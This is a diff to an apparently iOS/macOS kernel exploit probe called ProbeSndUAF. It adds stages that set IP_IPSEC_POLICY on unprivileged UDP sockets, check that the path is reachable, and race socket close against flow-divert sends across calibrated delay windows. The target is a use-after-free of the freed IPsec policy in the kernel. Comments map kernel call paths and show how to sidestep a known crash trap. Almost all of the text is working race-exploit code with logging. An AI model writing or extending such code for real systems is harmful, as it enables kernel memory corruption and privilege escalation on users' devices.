@@ -100,6 +100,46 @@
 #define SND_PKT_CONNECT          1
 #define SND_PKT_CONNECT_RESULT   2
 
+/* IP_IPSEC_POLICY experiment (stage P / stage E).
+ * 27.0.1 ip_output_list reaches ipsec4_getpolicybysock(so) after ip_insertoptions
+ * when udp_output called ipsec_setsocket(m, so) (requires inp->inp_sp != NULL).
+ * in_pcbdetach -> ipsec4_delete_pcbpolicy frees inp_sp/sp_in/sp_out and sets
+ * inp_sp=NULL, so the same close-vs-udp_output race may produce a second UAF
+ * (ipsec4_setspidx_inpcb bzero/writes spidx, ipsec4_getpolicybysock refcnt++).
+ * Race socket must NOT set IP_OPTIONS here: opt==NULL avoids the known
+ * ip_insertoptions bounds trap, so a timing miss stays harmless. */
+#ifndef IP_IPSEC_POLICY
+#define IP_IPSEC_POLICY 21
+#endif
+#define SND_SADB_X_EXT_POLICY       18
+#define SND_IPSEC_POLICY_IPSEC      2
+#define SND_IPSEC_POLICY_ENTRUST    3
+#define SND_IPSEC_POLICY_BYPASS     4
+#define SND_IPSEC_DIR_OUTBOUND      2
+#define SND_IPSEC_MODE_TRANSPORT    1
+#define SND_IPSEC_LEVEL_USE         1
+#define SND_IPSEC_KIND_ENTRUST      0
+#define SND_IPSEC_KIND_IPSEC        1
+#define SND_IPSEC_KIND_BYPASS       2
+struct snd_sadb_x_policy {
+    uint16_t sadb_x_policy_len;
+    uint16_t sadb_x_policy_exttype;
+    uint16_t sadb_x_policy_type;
+    uint8_t  sadb_x_policy_dir;
+    uint8_t  sadb_x_policy_reserved;
+    uint32_t sadb_x_policy_id;
+    uint32_t sadb_x_policy_reserved2;
+};
+struct snd_sadb_x_ipsecrequest {
+    uint16_t sadb_x_ipsecrequest_len;
+    uint16_t sadb_x_ipsecrequest_proto;
+    uint8_t  sadb_x_ipsecrequest_mode;
+    uint8_t  sadb_x_ipsecrequest_level;
+    uint16_t sadb_x_ipsecrequest_reqid;
+};
+_Static_assert(sizeof(struct snd_sadb_x_policy) == 16, "sadb_x_policy size");
+_Static_assert(sizeof(struct snd_sadb_x_ipsecrequest) == 8, "sadb_x_ipsecrequest size");
+
 #define SND_PAD_TLVS    384          /* 384 * 9 = 3456 bytes of dummy TLVs */
 #define SND_DEFAULT_PORT 9
 #define SND_TEST_DEST   "203.0.113.1" /* TEST-NET-3 (no local-network prompt) */
@@ -425,6 +465,146 @@ static int snd_make_udp(struct sockaddr_in *dst, int use_options, int use_boundi
     return u;
 }
 
+// ---------------------------------------------------------------------------
+// IP_IPSEC_POLICY helpers (stage P / stage P2 / stage E)
+// ---------------------------------------------------------------------------
+static const char *snd_ipsec_kind_name(int kind) {
+    switch (kind) {
+        case SND_IPSEC_KIND_ENTRUST: return "entrust";
+        case SND_IPSEC_KIND_IPSEC:   return "ipsec-esp-use";
+        case SND_IPSEC_KIND_BYPASS:  return "bypass";
+        default: return "?";
+    }
+}
+
+// Build a sadb_x_policy (host byte order, matches in-kernel struct layout):
+//   ENTRUST/BYPASS : 16 bytes, policy_len=2 (units of 8 bytes)
+//   IPSEC          : 16 + 8 bytes ipsecrequest (ESP, transport, level USE),
+//                    policy_len=3; req.len is true byte length (8).
+static size_t snd_build_secpolicy(uint8_t *buf, size_t cap, int kind) {
+    if (cap < 24) return 0;
+    memset(buf, 0, cap);
+    struct snd_sadb_x_policy *p = (struct snd_sadb_x_policy *)(void *)buf;
+    p->sadb_x_policy_exttype = SND_SADB_X_EXT_POLICY;
+    p->sadb_x_policy_dir = SND_IPSEC_DIR_OUTBOUND;
+    if (kind == SND_IPSEC_KIND_IPSEC) {
+        p->sadb_x_policy_len = 3;
+        p->sadb_x_policy_type = SND_IPSEC_POLICY_IPSEC;
+        struct snd_sadb_x_ipsecrequest *r =
+            (struct snd_sadb_x_ipsecrequest *)(void *)(buf + sizeof(*p));
+        r->sadb_x_ipsecrequest_len = (uint16_t)sizeof(*r);
+        r->sadb_x_ipsecrequest_proto = IPPROTO_ESP;
+        r->sadb_x_ipsecrequest_mode = SND_IPSEC_MODE_TRANSPORT;
+        r->sadb_x_ipsecrequest_level = SND_IPSEC_LEVEL_USE;
+        r->sadb_x_ipsecrequest_reqid = 0;
+        return 24;
+    }
+    p->sadb_x_policy_len = 2;
+    p->sadb_x_policy_type = (kind == SND_IPSEC_KIND_BYPASS)
+                            ? SND_IPSEC_POLICY_BYPASS : SND_IPSEC_POLICY_ENTRUST;
+    return 16;
+}
+
+static int snd_set_ipsec_policy(int u, int kind, int *out_err) {
+    uint8_t buf[32];
+    size_t n = snd_build_secpolicy(buf, sizeof buf, kind);
+    errno = 0;
+    int r = setsockopt(u, IPPROTO_IP, IP_IPSEC_POLICY, buf, (socklen_t)n);
+    int e = (r == 0) ? 0 : errno;
+    if (out_err) *out_err = e;
+    return r;
+}
+
+// Stage P: can an unprivileged app install IP_IPSEC_POLICY (so inp_sp != NULL)?
+// Returns a bitmask of kinds that setsockopt accepted. Also sends 8 bytes on a
+// successful policy to see whether the normal (non-flow-divert) send path works.
+static int snd_ipsec_policy_probe(struct sockaddr_in *dst) {
+    const int kinds[3] = { SND_IPSEC_KIND_ENTRUST, SND_IPSEC_KIND_IPSEC, SND_IPSEC_KIND_BYPASS };
+    int mask = 0;
+    for (int i = 0; i < 3; i++) {
+        int kind = kinds[i];
+        int u = socket(AF_INET, SOCK_DGRAM, 0);
+        if (u < 0) {
+            [[ProbeLog shared] log:@"snduaf: P ipsec_policy kind=%s socket fail errno=%d", snd_ipsec_kind_name(kind), errno];
+            continue;
+        }
+        int pe = 0;
+        int r = snd_set_ipsec_policy(u, kind, &pe);
+        [[ProbeLog shared] log:@"snduaf: P ipsec_policy kind=%s setsockopt(IP_IPSEC_POLICY) -> ret=%d errno=%d(%s)",
+            snd_ipsec_kind_name(kind), r, pe, strerror(pe)];
+        if (r == 0) {
+            mask |= (1 << kind);
+            uint8_t b[8];
+            memset(b, 0x50, sizeof b);
+            errno = 0;
+            ssize_t sr = sendto(u, b, sizeof b, 0, (struct sockaddr *)dst, sizeof *dst);
+            int se = errno;
+            int soerr = -1;
+            socklen_t sl = sizeof soerr;
+            (void)getsockopt(u, SOL_SOCKET, SO_ERROR, &soerr, &sl);
+            [[ProbeLog shared] log:@"snduaf: P ipsec_policy kind=%s sendto(8) -> %zd errno=%d(%s) soerr=%d",
+                snd_ipsec_kind_name(kind), sr, se, strerror(se), soerr];
+        }
+        close(u);
+    }
+    snd_write_last([NSString stringWithFormat:@"snduaf: P ipsec_mask=%d", mask]);
+    return mask;
+}
+
+// Stage P2: one complete (no race) flow-divert disable with an IPsec policy on
+// the UDP socket (no IP_OPTIONS). Validates that policy + unit token coexist and
+// that flow_divert_disable -> udp_output -> ip_output_list -> ipsec4_getpolicybysock
+// does not panic on the normal path.
+static int snd_group_single_shot(struct sockaddr_in *dst, uint32_t group, int ipsec_kind, const char *tag) {
+    int u = snd_make_udp(dst, 0, 1, NULL, NULL);
+    if (u < 0) {
+        [[ProbeLog shared] log:@"snduaf: %s socket fail errno=%d", tag, errno];
+        return 0;
+    }
+    if (ipsec_kind >= 0) {
+        int pe = 0;
+        int r = snd_set_ipsec_policy(u, ipsec_kind, &pe);
+        [[ProbeLog shared] log:@"snduaf: %s policy=%s ret=%d errno=%d(%s)",
+            tag, snd_ipsec_kind_name(ipsec_kind), r, pe, strerror(pe)];
+        if (r != 0) { close(u); return 0; }
+    }
+    uint8_t tok[64];
+    size_t tl = 0;
+    uint32_t zero = 0;
+    tl += snd_put_tlv(tok + tl, SND_TLV_CTL_UNIT, &zero, 4);
+    uint32_t aggb = htonl(1u << (group - 1));
+    tl += snd_put_tlv(tok + tl, 26 /* AGGREGATE_UNIT */, &aggb, 4);
+    errno = 0;
+    int tr = setsockopt(u, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tok, (socklen_t)tl);
+    int te = errno;
+    [[ProbeLog shared] log:@"snduaf: %s token(unit0 agg unit%u) ret=%d errno=%d(%s)",
+        tag, group, tr, te, strerror(te)];
+    if (tr != 0) { close(u); return 0; }
+    static uint8_t pay[1024];
+    memset(pay, 0x44, sizeof pay);
+    errno = 0;
+    ssize_t sr = sendto(u, pay, sizeof pay, 0, (struct sockaddr *)dst, sizeof *dst);
+    int se = errno;
+    [[ProbeLog shared] log:@"snduaf: %s sendto(1024) -> %zd errno=%d(%s)", tag, sr, se, strerror(se)];
+    usleep(100000);
+    int soerr = -1;
+    socklen_t sl = sizeof soerr;
+    (void)getsockopt(u, SOL_SOCKET, SO_ERROR, &soerr, &sl);
+    uint8_t tb[160];
+    socklen_t tgl = sizeof tb;
+    errno = 0;
+    int tgr = getsockopt(u, SOL_SOCKET, SND_SO_FLOW_DIVERT_TOKEN, tb, &tgl);
+    int tge = errno;
+    errno = 0;
+    ssize_t vr = sendto(u, pay, 5, 0, (struct sockaddr *)dst, sizeof *dst);
+    int ve = errno;
+    [[ProbeLog shared] log:@"snduaf: %s after 100ms: SO_ERROR=%d token_get ret=%d errno=%d(%s) sendto(5)->%zd errno=%d(%s)",
+        tag, soerr, tgr, tge, strerror(tge), vr, ve, strerror(ve)];
+    int ok = (tgr != 0 && vr == 5) ? 1 : 0;
+    close(u);
+    return ok;
+}
+
 // Control test: plain UDP socket with IP_OPTIONS/IP_BOUND_IF (no flow-divert).
 static void snd_plain_variant(struct sockaddr_in *dst, const char *tag,
                               int use_options, int use_boundif) {
@@ -628,6 +808,9 @@ void ProbeSndUAF(void) {
     g_snd_ifindex = snd_find_ifindex(&dst, g_snd_ifname, sizeof g_snd_ifname);
     [[ProbeLog shared] log:@"snduaf: route ifindex=%d name=\"%s\"", g_snd_ifindex, g_snd_ifname];
 
+    // Stage P: unprivileged IP_IPSEC_POLICY reachability (inp->inp_sp != NULL)
+    int ipsec_mask = snd_ipsec_policy_probe(&dst);
+
     // Stage A: isolate which socket options break flow_divert_disable
     snd_plain_variant(&dst, "ctl0", 0, 0);
     snd_plain_variant(&dst, "ctl1", 1, 0);
@@ -711,6 +894,32 @@ void ProbeSndUAF(void) {
         return;
     }
 
+    // Stage P2: single-shot disable with IP_IPSEC_POLICY (no race, no IP_OPTIONS)
+    int p2_entrust_ok = 0, p2_ipsec_ok = 0;
+    if (ipsec_mask & (1 << SND_IPSEC_KIND_ENTRUST)) {
+        p2_entrust_ok = snd_group_single_shot(&dst, reactive_unit, SND_IPSEC_KIND_ENTRUST, "P2-entrust");
+    }
+    if (ipsec_mask & (1 << SND_IPSEC_KIND_IPSEC)) {
+        p2_ipsec_ok = snd_group_single_shot(&dst, reactive_unit, SND_IPSEC_KIND_IPSEC, "P2-ipsec");
+    }
+    [[ProbeLog shared] log:@"snduaf: P2 result entrust_ok=%d ipsec_ok=%d", p2_entrust_ok, p2_ipsec_ok];
+
+    // Stage E policy choice: prefer IPSEC if P2 was clean (refcnt++ on currsp /
+    // req traversal), else ENTRUST (still reaches ipsec4_setspidx_inpcb writes).
+    int race_ipsec_kind = -1;
+    if ((ipsec_mask & (1 << SND_IPSEC_KIND_IPSEC)) && p2_ipsec_ok) race_ipsec_kind = SND_IPSEC_KIND_IPSEC;
+    else if ((ipsec_mask & (1 << SND_IPSEC_KIND_ENTRUST)) && p2_entrust_ok) race_ipsec_kind = SND_IPSEC_KIND_ENTRUST;
+    else if (ipsec_mask & (1 << SND_IPSEC_KIND_IPSEC)) race_ipsec_kind = SND_IPSEC_KIND_IPSEC;
+    else if (ipsec_mask & (1 << SND_IPSEC_KIND_ENTRUST)) race_ipsec_kind = SND_IPSEC_KIND_ENTRUST;
+    [[ProbeLog shared] log:@"snduaf: ipsec_mask=%d race_ipsec_kind=%s",
+        ipsec_mask, (race_ipsec_kind >= 0) ? snd_ipsec_kind_name(race_ipsec_kind) : "none"];
+    if (race_ipsec_kind < 0) {
+        [[ProbeLog shared] log:@"snduaf: IP_IPSEC_POLICY not permitted; skip ipsec inp_sp race"];
+        snd_write_last(@"snduaf: skip ipsec race (policy not permitted)");
+        close(kfd);
+        return;
+    }
+
     // Stage D: calibrate. After sendto() (CONNECT enqueued to provider) spin on
     // getsockopt(SO_FLOW_DIVERT_TOKEN) until it fails (SOF_FLOW_DIVERT cleared at
     // the start of flow_divert_disable). That timestamp approximates the moment
@@ -783,21 +992,24 @@ void ProbeSndUAF(void) {
         return;
     }
 
-    // Delay sweep around the calibrated flip time
-    uint64_t lo_us = 0, hi_us = 2000;
+    // Stage E delay sweep: ipsec4_getpolicybysock is reached later in
+    // ip_output_list (0xa55eb3c) than ip_insertoptions, so sweep from a bit
+    // before flip time up to flip_max + 1500us.
+    uint64_t lo_us = 0, hi_us = 3000;
     if (flip_n) {
-        lo_us = (flip_min > 200) ? flip_min - 200 : 0;
-        hi_us = flip_max + 400;
-        if (hi_us < lo_us + 200) hi_us = lo_us + 200;
+        lo_us = (flip_min > 100) ? flip_min - 100 : 0;
+        hi_us = flip_max + 1500;
+        if (hi_us < lo_us + 500) hi_us = lo_us + 500;
     }
-    if (hi_us > 5000) hi_us = 5000;
+    if (hi_us > 6000) hi_us = 6000;
     int nb = (int)((hi_us - lo_us) / 10);
     if (nb < 8) nb = 8;
     if (nb > SND_NBUCKET2) nb = SND_NBUCKET2;
     uint64_t step_us = (hi_us - lo_us + (uint64_t)nb - 1) / (uint64_t)nb;
     if (step_us < 1) step_us = 1;
-    [[ProbeLog shared] log:@"snduaf: race2 start range=[%llu..%llu]us nb=%d step=%lluus reactive_unit=%u",
-        (unsigned long long)lo_us, (unsigned long long)hi_us, nb, (unsigned long long)step_us, reactive_unit];
+    [[ProbeLog shared] log:@"snduaf: ipsecE start range=[%llu..%llu]us nb=%d step=%lluus reactive_unit=%u policy=%s",
+        (unsigned long long)lo_us, (unsigned long long)hi_us, nb, (unsigned long long)step_us,
+        reactive_unit, snd_ipsec_kind_name(race_ipsec_kind)];
 
     struct snd_bstat bs2[SND_NBUCKET2];
     memset(bs2, 0, sizeof bs2);
@@ -810,8 +1022,22 @@ void ProbeSndUAF(void) {
     uint64_t tfail_logged = 0;
 
     while (snd_now_s() < t_end) {
-        int u = snd_make_udp(&dst, 1, 1, NULL, NULL);
+        // No IP_OPTIONS here: opt==NULL so the known ip_insertoptions UAF trap
+        // cannot fire; we target inp->inp_sp (IPsec policy) freed by detach.
+        int u = snd_make_udp(&dst, 0, 1, NULL, NULL);
         if (u < 0) { token_fail++; continue; }
+        int pe = 0;
+        if (snd_set_ipsec_policy(u, race_ipsec_kind, &pe) != 0) {
+            token_fail++;
+            if (tfail_logged < 8) {
+                tfail_logged++;
+                [[ProbeLog shared] log:@"snduaf: ipsecE policy FAIL kind=%s errno=%d(%s) round=%llu",
+                    snd_ipsec_kind_name(race_ipsec_kind), pe, strerror(pe), rounds];
+            }
+            close(u);
+            if (token_fail > 2000) break;
+            continue;
+        }
         uint8_t tok[64];
         size_t tl = 0;
         uint32_t zero = 0;
@@ -825,7 +1051,7 @@ void ProbeSndUAF(void) {
             token_fail++;
             if (tfail_logged < 8) {
                 tfail_logged++;
-                [[ProbeLog shared] log:@"snduaf: race2 token FAIL ret=%d errno=%d(%s) round=%llu", tr, te, strerror(te), rounds];
+                [[ProbeLog shared] log:@"snduaf: ipsecE token FAIL ret=%d errno=%d(%s) round=%llu", tr, te, strerror(te), rounds];
             }
             close(u);
             if (token_fail > 2000) break;
@@ -877,7 +1103,7 @@ void ProbeSndUAF(void) {
         if (cerr != 0) {
             close_err++;
             if (close_err <= 8) {
-                [[ProbeLog shared] log:@"snduaf: race2 close errno=%d(%s) round=%llu fd=%d", cerr, strerror(cerr), rounds, u];
+                [[ProbeLog shared] log:@"snduaf: ipsecE close errno=%d(%s) round=%llu fd=%d", cerr, strerror(cerr), rounds, u];
             }
             close(u);
         }
@@ -894,7 +1120,7 @@ void ProbeSndUAF(void) {
         if (detail_logs < 24 || close_us > 200.0) {
             if (detail_logs < 48) {
                 detail_logs++;
-                [[ProbeLog shared] log:@"snduaf: r2=%llu delay=%.1fus send=%.1fus cstart=%+.1f cend=%+.1f close=%.1fus%s",
+                [[ProbeLog shared] log:@"snduaf: e2=%llu delay=%.1fus send=%.1fus cstart=%+.1f cend=%+.1f close=%.1fus%s",
                     rounds, (double)delay_ns / 1000.0, send_us,
                     ((double)tc0 - (double)tsig) / 1000.0, ((double)tc1 - (double)tsig) / 1000.0,
                     close_us, is_inside ? " INSIDE-SENDTO" : ""];
@@ -905,9 +1131,11 @@ void ProbeSndUAF(void) {
         double tn = snd_now_s();
         if (tn - t_last_log >= 1.0) {
             t_last_log = tn;
-            [[ProbeLog shared] log:@"snduaf: r2 t=%.0fs rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu | close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu",
+            [[ProbeLog shared] log:@"snduaf: e2 t=%.0fs rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu | close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu",
                 tn - t_start, rounds, token_fail, send_fail, close_err, inside,
                 cb_all[0], cb_all[1], cb_all[2], cb_all[3], cb_all[4]];
+            snd_write_last([NSString stringWithFormat:@"snduaf: ipsecE t=%.0fs rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu",
+                tn - t_start, rounds, token_fail, send_fail, close_err, inside]);
         }
     }
 
@@ -915,12 +1143,12 @@ void ProbeSndUAF(void) {
     atomic_fetch_add(&g_closer_req, 1);
     pthread_join(cth, NULL);
 
-    [[ProbeLog shared] log:@"snduaf: done rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu stuck=%llu",
+    [[ProbeLog shared] log:@"snduaf: ipsecE done rounds=%llu tfail=%llu sfail=%llu cerr=%llu inside=%llu stuck=%llu",
         rounds, token_fail, send_fail, close_err, inside, stuck];
     for (int i = 0; i < nb; i++) {
         struct snd_bstat *st = &bs2[i];
         if (!st->n) continue;
-        [[ProbeLog shared] log:@"snduaf: bucket2 %d delay~%llu-%lluus n=%llu inside=%llu sfail=%llu cerr=%llu close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu avg_send=%.1f avg_close=%.1f",
+        [[ProbeLog shared] log:@"snduaf: bucketE %d delay~%llu-%lluus n=%llu inside=%llu sfail=%llu cerr=%llu close_us <10:%llu 10-30:%llu 30-100:%llu 100-300:%llu >=300:%llu avg_send=%.1f avg_close=%.1f",
             i, (unsigned long long)(lo_us + (uint64_t)i * step_us),
             (unsigned long long)(lo_us + (uint64_t)(i + 1) * step_us),
             st->n, st->inside, st->send_err, st->close_err,
@@ -929,7 +1157,7 @@ void ProbeSndUAF(void) {
             st->n ? (double)st->sum_close_us / (double)st->n : 0.0];
     }
 
-    snd_write_last(@"snduaf: done");
+    snd_write_last(@"snduaf: ipsecE done");
     close(kfd);
     [[ProbeLog shared] log:@"snduaf: end"];
 }
